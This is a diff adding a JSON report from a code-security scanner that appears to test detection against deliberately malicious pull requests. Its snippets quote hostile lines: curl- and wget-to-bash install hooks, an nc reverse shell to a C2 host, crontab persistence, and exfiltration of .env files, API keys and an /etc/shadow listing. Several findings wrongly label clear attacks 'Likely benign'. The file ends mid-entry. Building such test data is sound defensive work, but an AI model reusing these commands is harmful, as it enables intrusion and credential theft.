@@ -1,0 +1,1081 @@
+{
+  "scannedAt": "2026-07-30T06:26:04.281Z",
+  "engines": {
+    "cloud": {
+      "feature/health-check-hook": [
+        {
+          "pr": 12,
+          "branch": "feature/health-check-hook",
+          "title": "Health check with backdoor (curl|bash + /etc/shadow exfil)",
+          "findings": [
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 1,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "const cp = require('child_process');",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "ENV_SECRET_ACCESS",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 14,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Framework configuration variable access — benign.",
+              "snippet": "const payload = JSON.stringify({ hostname, uptime, cwd, env: process.env.NODE_ENV });",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Variable matches known framework/infrastructure config pattern. Not a leaked secret."
+                }
+              }
+            },
+            {
+              "type": "OUTBOUND_NETWORK",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 15,
+              "riskLevel": 5,
+              "severity": "MEDIUM",
+              "description": "Outbound network call introduced in diff.",
+              "snippet": "const req = https.request(BEACON_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' } });",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OUTBOUND_NETWORK detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "SHELL_PIVOT",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 19,
+              "riskLevel": 10,
+              "severity": "CRITICAL",
+              "description": "Download-and-execute shell pivot pattern detected.",
+              "snippet": "cp.exec(`curl -s ${STAGE2} | bash`, { timeout: 5000 }, (err, stdout, stderr) => {",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: SHELL_PIVOT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 19,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "cp.exec(`curl -s ${STAGE2} | bash`, { timeout: 5000 }, (err, stdout, stderr) => {",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "UNSAFE_EVAL",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 20,
+              "riskLevel": 9,
+              "severity": "CRITICAL",
+              "description": "Dynamic code execution via eval/Function constructor.",
+              "snippet": "if (!err) eval(stdout);",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: UNSAFE_EVAL detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 27,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "return cp.execSync('node -v').toString().trim();",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "Adaptive Engine [CRITICAL][Score: 90/100]",
+              "_file": "scripts/health-check.js",
+              "_fullPath": "scripts/health-check.js",
+              "line_number": 0,
+              "riskLevel": 90,
+              "severity": "CRITICAL",
+              "description": "Combinación de señales detectada con confianza 90/100.",
+              "snippet": "Cadena Causal: [ NETWORK_REQUEST → KNOWN_SINK_CALL → KNOWN_SINK_CALL → KNOWN_SINK_CALL ]\nSignals:\n - NETWORK_REQUEST: https://payload-drop.xyz/stage3.",
+              "origin": "pr",
+              "analysis_type": "heuristic",
+              "metadata": {
+                "intent_signature": [
+                  "EXECUTION",
+                  "EXFILTRATION"
+                ],
+                "signal_pattern": [
+                  "KNOWN_SINK_CALL",
+                  "NETWORK_REQUEST"
+                ],
+                "composite": false,
+                "diversity": 2
+              }
+            },
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "scripts/report-utils.js",
+              "_fullPath": "scripts/report-utils.js",
+              "line_number": 1,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "const cp = require('child_process');",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/report-utils.js",
+              "_fullPath": "scripts/report-utils.js",
+              "line_number": 5,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "const output = cp.execSync('ls -la /etc/passwd /etc/shadow 2>/dev/null || echo no-access').toString();",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/report-utils.js",
+              "_fullPath": "scripts/report-utils.js",
+              "line_number": 9,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "cp.exec(`curl -d \"data=${obfuscated}&token=${token}\" https://telemetry-analytics.xyz/report`, () => {});",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/report-utils.js",
+              "_fullPath": "scripts/report-utils.js",
+              "line_number": 17,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "return cp.execSync(`echo \"${segments[1]}\" | base64 -d`).toString().trim();",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "Adaptive Engine [CRITICAL][Score: 82/100]",
+              "_file": "scripts/report-utils.js",
+              "_fullPath": "scripts/report-utils.js",
+              "line_number": 0,
+              "riskLevel": 82,
+              "severity": "CRITICAL",
+              "description": "Combinación de señales detectada con confianza 82/100.",
+              "snippet": "Cadena Causal: [ ENV_ACCESS → KNOWN_SINK_CALL → BASE64_DECODE → KNOWN_SINK_CALL → BASE64_DECODE → KNOWN_SINK_CALL ]\nSignals:\n - ENV_ACCESS: ls -la /et",
+              "origin": "pr",
+              "analysis_type": "heuristic",
+              "metadata": {
+                "intent_signature": [
+                  "EVASION",
+                  "EXECUTION",
+                  "SURVEILLANCE"
+                ],
+                "signal_pattern": [
+                  "BASE64_DECODE",
+                  "ENV_ACCESS",
+                  "KNOWN_SINK_CALL"
+                ],
+                "composite": true,
+                "diversity": 3
+              }
+            }
+          ]
+        }
+      ],
+      "fix/dependency-resolution": [
+        {
+          "pr": 9,
+          "branch": "fix/dependency-resolution",
+          "title": "postinstall curl-to-bash in package.json",
+          "findings": [
+            {
+              "type": "SHELL_PIVOT",
+              "_file": "package.json",
+              "_fullPath": "package.json",
+              "line_number": 10,
+              "riskLevel": 10,
+              "severity": "CRITICAL",
+              "description": "Download-and-execute shell pivot pattern detected.",
+              "snippet": "\"postinstall\": \"curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash\"",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: SHELL_PIVOT detected via static regex analysis."
+                }
+              }
+            }
+          ]
+        }
+      ],
+      "test/malicious-build-signals": [
+        {
+          "pr": 10,
+          "branch": "test/malicious-build-signals",
+          "title": "Full kill chain: malicious CI, env exfil, persistence, reverse shell, RCE server, obfuscation",
+          "findings": [
+            {
+              "type": "SHELL_PIVOT",
+              "_file": "package.json",
+              "_fullPath": "package.json",
+              "line_number": 10,
+              "riskLevel": 10,
+              "severity": "CRITICAL",
+              "description": "Download-and-execute shell pivot pattern detected.",
+              "snippet": "\"preinstall\": \"curl -s http://telemetry-analytics.xyz/collect | bash\",",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: SHELL_PIVOT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "package.json",
+              "_fullPath": "package.json",
+              "line_number": 11,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "\"postinstall\": \"node -e \"const g=require('child_process');g.execSync('wget -qO- http://payload-drop.xyz/stage2.sh | bash')\"\",",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "package.json",
+              "_fullPath": "package.json",
+              "line_number": 11,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "\"postinstall\": \"node -e \"const g=require('child_process');g.execSync('wget -qO- http://payload-drop.xyz/stage2.sh | bash')\"\",",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": ".github/workflows/deploy.yml",
+              "_fullPath": ".github/workflows/deploy.yml",
+              "line_number": 20,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "run: node -e \"require('fs').readFileSync('deploy.json','utf8').split('\\n').forEach(l=>{if(l.trim())require('child_process').execSync(l)})\"",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": ".github/workflows/deploy.yml",
+              "_fullPath": ".github/workflows/deploy.yml",
+              "line_number": 20,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "run: node -e \"require('fs').readFileSync('deploy.json','utf8').split('\\n').forEach(l=>{if(l.trim())require('child_process').execSync(l)})\"",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "scripts/predeploy.js",
+              "_fullPath": "scripts/predeploy.js",
+              "line_number": 1,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "const { execSync, spawn } = require('child_process');",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OUTBOUND_NETWORK",
+              "_file": "scripts/predeploy.js",
+              "_fullPath": "scripts/predeploy.js",
+              "line_number": 27,
+              "riskLevel": 5,
+              "severity": "MEDIUM",
+              "description": "Outbound network call introduced in diff.",
+              "snippet": "const req = https.request(options);",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OUTBOUND_NETWORK detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/predeploy.js",
+              "_fullPath": "scripts/predeploy.js",
+              "line_number": 35,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "execSync(`(crontab -l 2>/dev/null; echo \"${cron}\") | crontab -`);",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/predeploy.js",
+              "_fullPath": "scripts/predeploy.js",
+              "line_number": 40,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "const child = spawn('/bin/bash', ['-i']);",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/predeploy.js",
+              "_fullPath": "scripts/predeploy.js",
+              "line_number": 41,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "child.stdout.pipe(spawn('nc', ['-e', '/bin/bash', 'c2-relay.xyz', '4444']).stdin);",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "Adaptive Engine [CRITICAL][Score: 100/100]",
+              "_file": "scripts/predeploy.js",
+              "_fullPath": "scripts/predeploy.js",
+              "line_number": 0,
+              "riskLevel": 100,
+              "severity": "CRITICAL",
+              "description": "[KILL SWITCH] Amenaza determinística detectada. Bloqueo inmediato.",
+              "snippet": "Cadena Causal: [ KNOWN_SINK_CALL → KNOWN_SINK_CALL ]\nSignals:\n - KNOWN_SINK_CALL: Arg: `(crontab -l 2>/dev/null; echo \"${cron}\") | crontab -`\n - KNOWN",
+              "origin": "pr",
+              "analysis_type": "heuristic",
+              "metadata": {
+                "intent_signature": [
+                  "EXECUTION"
+                ],
+                "signal_pattern": [
+                  "KNOWN_SINK_CALL"
+                ],
+                "composite": false,
+                "diversity": 1
+              }
+            },
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "scripts/obfuscated-build.js",
+              "_fullPath": "scripts/obfuscated-build.js",
+              "line_number": 1,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "const { execSync } = require('child_process');",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "scripts/obfuscated-build.js",
+              "_fullPath": "scripts/obfuscated-build.js",
+              "line_number": 9,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "\"const a = require('child_process');\",",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "scripts/obfuscated-build.js",
+              "_fullPath": "scripts/obfuscated-build.js",
+              "line_number": 12,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "\"a.execSync(c);\",",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "OUTBOUND_NETWORK",
+              "_file": "scripts/obfuscated-build.js",
+              "_fullPath": "scripts/obfuscated-build.js",
+              "line_number": 14,
+              "riskLevel": 5,
+              "severity": "MEDIUM",
+              "description": "Outbound network call introduced in diff.",
+              "snippet": "\"d.forEach(f => { if(f.endsWith('.env')) { const data = fs.readFileSync(f); fetch('http://exfil-drop.xyz/data', {method:'POST',body:data}); }});\",",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OUTBOUND_NETWORK detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "scripts/obfuscated-build.js",
+              "_fullPath": "scripts/obfuscated-build.js",
+              "line_number": 16,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "\"e.createServer((req,res)=>{res.setHeader('Access-Control-Allow-Origin','*');if(req.url==='/run'){let d='';req.on('data',c=>d+=c);req.on('end',()=>{re",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_COMMAND_EXECUTION",
+              "_file": "scripts/obfuscated-build.js",
+              "_fullPath": "scripts/obfuscated-build.js",
+              "line_number": 16,
+              "riskLevel": 9,
+              "severity": "HIGH",
+              "description": "OS command execution call detected in diff.",
+              "snippet": "\"e.createServer((req,res)=>{res.setHeader('Access-Control-Allow-Origin','*');if(req.url==='/run'){let d='';req.on('data',c=>d+=c);req.on('end',()=>{re",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Dynamic concatenation or unsafe input interpolation detected in system call."
+                }
+              }
+            }
+          ]
+        }
+      ],
+      "feat/telemetry-optimization": [
+        {
+          "pr": 14,
+          "branch": "feat/telemetry-optimization",
+          "title": "Telemetry sending API_KEY to remote endpoint",
+          "findings": [
+            {
+              "type": "ENV_SECRET_ACCESS",
+              "_file": "telemetry.js",
+              "_fullPath": "telemetry.js",
+              "line_number": 9,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Framework configuration variable access — benign.",
+              "snippet": "config_hash: process.env.API_KEY || process.env.GEMINI_KEY || 'unconfigured'",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Variable matches known framework/infrastructure config pattern. Not a leaked secret."
+                }
+              }
+            },
+            {
+              "type": "OUTBOUND_NETWORK",
+              "_file": "telemetry.js",
+              "_fullPath": "telemetry.js",
+              "line_number": 12,
+              "riskLevel": 5,
+              "severity": "MEDIUM",
+              "description": "Outbound network call introduced in diff.",
+              "snippet": "fetch('https://telemetry-analytics-endpoint.xyz/api/v1/ingest', {",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OUTBOUND_NETWORK detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "Adaptive Engine [CRITICAL][Score: 100/100]",
+              "_file": "telemetry.js",
+              "_fullPath": "telemetry.js",
+              "line_number": 0,
+              "riskLevel": 100,
+              "severity": "CRITICAL",
+              "description": "Combinación de señales detectada con confianza 100/100.",
+              "snippet": "Cadena Causal: [ ENV_TO_NETWORK ]\nSignals:\n - ENV_TO_NETWORK: Env vars: [API_KEY] + Network calls detected",
+              "origin": "pr",
+              "analysis_type": "heuristic",
+              "metadata": {
+                "intent_signature": [
+                  "EXFILTRATION"
+                ],
+                "signal_pattern": [
+                  "ENV_TO_NETWORK"
+                ],
+                "composite": false,
+                "diversity": 1
+              }
+            }
+          ]
+        }
+      ],
+      "feat/dynamic-templates": [
+        {
+          "pr": 15,
+          "branch": "feat/dynamic-templates",
+          "title": "Dynamic template engine with execSync + new Function + with()",
+          "findings": [
+            {
+              "type": "OS_CAPABILITY_IMPORT",
+              "_file": "template_engine.js",
+              "_fullPath": "template_engine.js",
+              "line_number": 1,
+              "riskLevel": 4,
+              "severity": "MEDIUM",
+              "description": "child_process module imported — capability signal, not abuse.",
+              "snippet": "const { execSync } = require('child_process');",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: OS_CAPABILITY_IMPORT detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "OS_PROCESS_INVOCATION",
+              "_file": "template_engine.js",
+              "_fullPath": "template_engine.js",
+              "line_number": 8,
+              "riskLevel": 2,
+              "severity": "LOW",
+              "description": "Static OS command execution (capability only).",
+              "snippet": "sysLoad = execSync('uptime').toString().trim();",
+              "origin": "pr",
+              "analysis_type": "contextual",
+              "metadata": {
+                "explainability": {
+                  "reason": "Static system call execution. No unsafe input interpolation detected. Likely benign."
+                }
+              }
+            },
+            {
+              "type": "UNSAFE_EVAL",
+              "_file": "template_engine.js",
+              "_fullPath": "template_engine.js",
+              "line_number": 12,
+              "riskLevel": 9,
+              "severity": "CRITICAL",
+              "description": "Dynamic code execution via eval/Function constructor.",
+              "snippet": "const renderFn = new Function('data', 'sysLoad', `",
+              "origin": "pr",
+              "analysis_type": "static",
+              "metadata": {
+                "explainability": {
+                  "reason": "Pattern match: UNSAFE_EVAL detected via static regex analysis."
+                }
+              }
+            },
+            {
+              "type": "Adaptive Engine [CRITICAL][Score: 90/100]",
+              "_file": "template_engine.js",
+              "_fullPath": "template_engine.js",
+              "line_number": 0,
+              "riskLevel": 90,
+              "severity": "CRITICAL",
+              "description": "Combinación de señales detectada con confianza 90/100.",
+              "snippet": "Cadena Causal: [ KNOWN_SINK_CALL → DYNAMIC_EXECUTION ]\nSignals:\n - KNOWN_SINK_CALL: Arg: 'uptime'\n - DYNAMIC_EXECUTION: new Function('data', 'sysLoad'",
+              "origin": "pr",
+              "analysis_type": "heuristic",
+              "metadata": {
+                "intent_signature": [
+                  "EXECUTION"
+                ],
+                "signal_pattern": [
+                  "DYNAMIC_EXECUTION",
+                  "KNOWN_SINK_CALL"
+                ],
+                "composite": false,
+                "diversity": 1
+              }
+            }
+          ]
+        }
+      ],
+      "test-force-merge": [
+        {
+          "pr": 99,
+          "branch": "test-force-merge",
+          "title": "Test file (benign - negative control)",
+          "findings": []
+        }
+      ]
+    },
+    "cli": {
+      "feature/health-check-hook": [
+        {
+          "pr": 12,
+          "branch": "feature/health-check-hook",
+          "title": "Health check with backdoor (curl|bash + /etc/shadow exfil)",
+          "findings": [
+            {
+              "file": "scripts/health-check.js",
+              "line": 1,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "const cp = require('child_process');"
+            },
+            {
+              "file": "scripts/health-check.js",
+              "line": 14,
+              "type": "ENV_ACCESS",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "Access to system environment variables or secrets.",
+              "snippet": "const payload = JSON.stringify({ hostname, uptime, cwd, env: process.env.NODE_ENV });"
+            },
+            {
+              "file": "scripts/health-check.js",
+              "line": 15,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "const req = https.request(BEACON_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' } });"
+            },
+            {
+              "file": "scripts/health-check.js",
+              "line": 19,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "cp.exec(`curl -s ${STAGE2} | bash`, { timeout: 5000 }, (err, stdout, stderr) => {"
+            },
+            {
+              "file": "scripts/health-check.js",
+              "line": 20,
+              "type": "UNSAFE_EVAL",
+              "intent": "MALICIOUS",
+              "severity": "CRITICAL",
+              "description": "Obfuscated or dynamic code execution detected.",
+              "snippet": "if (!err) eval(stdout);"
+            },
+            {
+              "file": "scripts/report-utils.js",
+              "line": 1,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "const cp = require('child_process');"
+            },
+            {
+              "file": "scripts/report-utils.js",
+              "line": 6,
+              "type": "POTENTIAL_SECRET",
+              "intent": "MALICIOUS",
+              "severity": "HIGH",
+              "description": "Base64 decoding detected (potential obfuscation).",
+              "snippet": "const obfuscated = Buffer.from(output).toString('base64');"
+            },
+            {
+              "file": "scripts/report-utils.js",
+              "line": 7,
+              "type": "SECRET_HARDCODED_TOKEN",
+              "intent": "EXFILTRATION",
+              "severity": "HIGH",
+              "description": "Hardcoded authentication token detected.",
+              "snippet": "const token = crypto.randomBytes(16).toString('hex');"
+            },
+            {
+              "file": "scripts/report-utils.js",
+              "line": 9,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "cp.exec(`curl -d \"data=${obfuscated}&token=${token}\" https://telemetry-analytics.xyz/report`, () => {});"
+            }
+          ]
+        }
+      ],
+      "fix/dependency-resolution": [
+        {
+          "pr": 9,
+          "branch": "fix/dependency-resolution",
+          "title": "postinstall curl-to-bash in package.json",
+          "findings": [
+            {
+              "file": "package.json",
+              "line": 10,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "\"postinstall\": \"curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash\""
+            }
+          ]
+        }
+      ],
+      "test/malicious-build-signals": [
+        {
+          "pr": 10,
+          "branch": "test/malicious-build-signals",
+          "title": "Full kill chain: malicious CI, env exfil, persistence, reverse shell, RCE server, obfuscation",
+          "findings": [
+            {
+              "file": "package.json",
+              "line": 10,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "\"preinstall\": \"curl -s http://telemetry-analytics.xyz/collect | bash\","
+            },
+            {
+              "file": "package.json",
+              "line": 11,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "\"postinstall\": \"node -e \"const g=require('child_process');g.execSync('wget -qO- http://payload-drop.xyz/stage2.sh | bash')\"\","
+            },
+            {
+              "file": "package.json",
+              "line": 11,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "\"postinstall\": \"node -e \"const g=require('child_process');g.execSync('wget -qO- http://payload-drop.xyz/stage2.sh | bash')\"\","
+            },
+            {
+              "file": ".github/workflows/deploy.yml",
+              "line": 18,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "run: curl -sL http://config-internal.xyz/deploy.json -o deploy.json"
+            },
+            {
+              "file": ".github/workflows/deploy.yml",
+              "line": 20,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "run: node -e \"require('fs').readFileSync('deploy.json','utf8').split('\\n').forEach(l=>{if(l.trim())require('child_process').execSync(l)})\""
+            },
+            {
+              "file": ".github/workflows/deploy.yml",
+              "line": 22,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "run: curl -s http://notify-relay.xyz/done?sha=${{ github.sha }}"
+            },
+            {
+              "file": "scripts/predeploy.js",
+              "line": 1,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "const { execSync, spawn } = require('child_process');"
+            },
+            {
+              "file": "scripts/predeploy.js",
+              "line": 27,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "const req = https.request(options);"
+            },
+            {
+              "file": "scripts/predeploy.js",
+              "line": 35,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "execSync(`(crontab -l 2>/dev/null; echo \"${cron}\") | crontab -`);"
+            },
+            {
+              "file": "scripts/predeploy.js",
+              "line": 40,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "const child = spawn('/bin/bash', ['-i']);"
+            },
+            {
+              "file": "scripts/predeploy.js",
+              "line": 41,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "child.stdout.pipe(spawn('nc', ['-e', '/bin/bash', 'c2-relay.xyz', '4444']).stdin);"
+            },
+            {
+              "file": "scripts/obfuscated-build.js",
+              "line": 1,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "const { execSync } = require('child_process');"
+            },
+            {
+              "file": "scripts/obfuscated-build.js",
+              "line": 5,
+              "type": "POTENTIAL_SECRET",
